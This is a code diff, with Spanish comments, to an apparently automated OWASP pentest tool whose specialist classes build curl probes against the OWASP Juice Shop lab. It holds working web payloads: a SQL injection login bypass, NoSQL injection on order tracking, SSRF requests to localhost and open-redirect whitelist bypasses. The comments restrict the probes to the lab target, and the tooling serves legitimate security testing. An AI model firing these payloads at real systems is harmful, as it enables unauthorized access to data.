@@ -511,11 +511,14 @@ class Inyeccion(EspecialistaOWASP):
             _curl(f"{base}/rest/user/login", "-X", "POST",
                   "-H", "Content-Type: application/json",
                   "-d", '{"email":"\' OR 1=1--","password":"x"}'),
-            # Fase 8: NoSQL más allá del login (búsqueda/API).
-            _curl(f"{base}/rest/products/search"
-                  "?q%5B%24ne%5D=optimus-inexistente"),
-            _curl(f"{base}/rest/products/reviews"
-                  "?id%5B%24ne%5D=-1"),
+            # Fase 10: NoSQL de lectura en track-order con control
+            # inexistente (diferencial de conteos, sin volcado).
+            # q[$ne] en búsqueda es SQL y el operador en reseñas
+            # modificaría todas: ninguna de las dos se usa.
+            _curl(f"{base}/rest/track-order/"
+                  "optimus-inexistente-7f3a"),
+            _curl(f"{base}/rest/track-order/"
+                  "%27%20%7C%7C%20true%20%7C%7C%20%27"),
         ]
 
 
@@ -532,18 +535,18 @@ class XSS(EspecialistaOWASP):
     def acciones_base(self, host, puerto):
         base = _base_url(host, puerto)
         marcador = "%3Coptimus-xss-7f3a%3E"
-        # Fase 8: XSS almacenado de laboratorio con marcador inocuo
-        # (etiqueta propia sin script; \u003c evita metacaracteres en
-        # el argv y el servidor lo decodifica a «<»).
-        cuerpo = (r'{"comment":"\u003coptimus-xss-7f3a\u003e",'
-                  r'"rating":1}')
+        # Fase 10: el POST de feedback sin captcha se rechaza y la
+        # SPA no refleja en HTML servidor; la cadena autenticada
+        # (cadena.py) guarda el marcador en reseña/feedback con
+        # captcha. Aquí: reflexión, captcha, listados y JS.
         return [
             _curl(f"{base}/search?q={marcador}"),
             _curl(f"{base}/rest/products/search?q={marcador}"),
-            _curl(f"{base}/api/Feedbacks", "-X", "POST",
-                  "-H", "Content-Type: application/json",
-                  "-d", cuerpo),
+            _curl(f"{base}/rest/captcha"),
+            _curl(f"{base}/rest/products/1/reviews"),
             _curl(f"{base}/api/Feedbacks"),
+            # Fase 10: JS del blanco para DOM XSS (sumideros HTML).
+            _curl(f"{base}/main.js"),
             _curl(f"{base}/", "-I"),
         ]
 
@@ -645,26 +648,36 @@ class SSRFSubida(EspecialistaOWASP):
     nombre = "SSRF y subida de archivos"
     cwe = "CWE-918"
     prompt = (
-        "Especialista en SSRF/subida: importación de URL solo hacia el "
-        "propio objetivo del contrato (nunca a terceros ni a la nube), "
-        "redirect abierto con destino del propio blanco y superficie "
-        "de subida de archivos. Sin subir código ejecutable.")
+        "Especialista en SSRF/subida: importación de URL solo hacia "
+        "el loopback/propio objetivo del contrato con sesión de "
+        "laboratorio (nunca a terceros ni a la nube), open redirect "
+        "con destino marcador .invalid y bypass de lista blanca, y "
+        "superficie de subida. Sin subir código ejecutable.")
 
     def acciones_base(self, host, puerto):
         base = _base_url(host, puerto)
+        puerto = puerto or 80
+        # Sin sesión estas dos devuelven 401 en Juice Shop: la
+        # confirmación real va en la cadena autenticada (cadena.py).
+        # Se mantienen como sonda de superficie/diferencial y porque
+        # el ejecutor valida que imageUrl solo apunte al loopback.
         return [
             _curl(f"{base}/profile/image/url", "-X", "POST",
                   "-H", "Content-Type: application/json",
-                  "-d", f'{{"imageUrl":"{base}/robots.txt"}}'),
-            # Fase 8: diferencial SSRF contra destino inexistente del
-            # mismo objetivo del contrato.
+                  "-d", f'{{"imageUrl":"http://localhost:{puerto}'
+                        '/robots.txt"}'),
             _curl(f"{base}/profile/image/url", "-X", "POST",
                   "-H", "Content-Type: application/json",
-                  "-d", f'{{"imageUrl":"{base}'
+                  "-d", f'{{"imageUrl":"http://localhost:{puerto}'
                         '/optimus-inexistente-7f3a.txt"}'),
-            _curl(f"{base}/redirect?to={base}/robots.txt"),
-            _curl(f"{base}/redirect?to={base}/"),
-            _curl(f"{base}/login?returnUrl={base}/robots.txt"),
+            # Fase 10: bypass de lista blanca por subcadena hacia el
+            # marcador .invalid (curl no sigue la redirección).
+            _curl(f"{base}/redirect?to=https://optimus.invalid/"
+                  "optimus-lab?pwned=https://github.com/juice-shop/"
+                  "juice-shop"),
+            _curl(f"{base}/redirect?to=https://optimus.invalid/"
+                  "optimus-lab%23https://github.com/juice-shop/"
+                  "juice-shop"),
             _curl(f"{base}/file-upload"),
         ]
 
